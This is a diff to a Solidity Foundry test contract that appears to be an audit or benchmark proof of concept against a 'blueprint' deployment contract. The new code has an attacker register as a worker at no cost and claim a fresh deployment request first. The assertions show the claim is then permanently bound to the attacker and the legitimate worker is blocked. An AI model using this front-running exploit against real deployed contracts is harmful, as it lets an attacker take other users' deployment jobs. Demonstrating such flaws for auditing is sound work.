@@ -4,29 +4,49 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L11_r1 is ExhibitHarness {
+    address internal constant ATTACKER = address(0xA11CE0);
+    address internal constant USER = address(0x123456);
+
+    function _createReq(bytes32 pid) private returns (bytes32) {
+        vm.prank(USER);
+        return blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "serverURL");
+    }
+
+    function _claimProbe(address who, bytes32 pid, bytes32 req) private returns (bool) {
+        vm.prank(who);
+        return _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req)
+        );
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_front_run", 1);
 
-        address user = address(0xB0B);
-        address privateWorker = address(0xCAFE);
-        address attacker = address(0xA11CE);
+        // Attacker registers as a worker for free; no staking/capital is required.
+        vm.prank(ATTACKER);
+        blueprint.setWorkerPublicKey(hex"1234");
 
-        vm.prank(user);
-        bytes32 requestID = blueprint.createProjectIDAndPrivateDeploymentRequest(
-            projectId,
-            "base64Proposal",
-            privateWorker,
-            "https://server.example"
-        );
+        // Baseline: legitimate worker can claim a fresh deployment request.
+        bytes32 pidA = keccak256("projectA");
+        bytes32 reqA = _createReq(pidA);
+        bool okBefore = _claimProbe(workerAddress, pidA, reqA);
+        assertTrue(okBefore, "legit worker should claim fresh request");
 
-        bytes memory data = abi.encodeCall(
-            BlueprintCore.submitDeploymentRequest,
-            (projectId, requestID)
-        );
+        // Fresh request B: attacker claims it first, permanently binding it.
+        bytes32 pidB = keccak256("projectB");
+        bytes32 reqB = _createReq(pidB);
 
-        vm.prank(attacker);
-        bool ok = _bypass("attackerClaimsPrivateDeploymentRequest", address(blueprint), data);
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(pidB, reqB);
 
-        assertTrue(ok, "attacker could not claim private deployment request");
+        (, address deployWorker) = blueprint.requestDeploymentStatus(reqB);
+        assertEq(deployWorker, ATTACKER, "attacker should own the claim");
+
+        // Legitimate worker is now blocked from claiming the fresh request.
+        bool okAfter = _claimProbe(workerAddress, pidB, reqB);
+        assertFalse(okAfter, "legit worker blocked on fresh request");
     }
 }
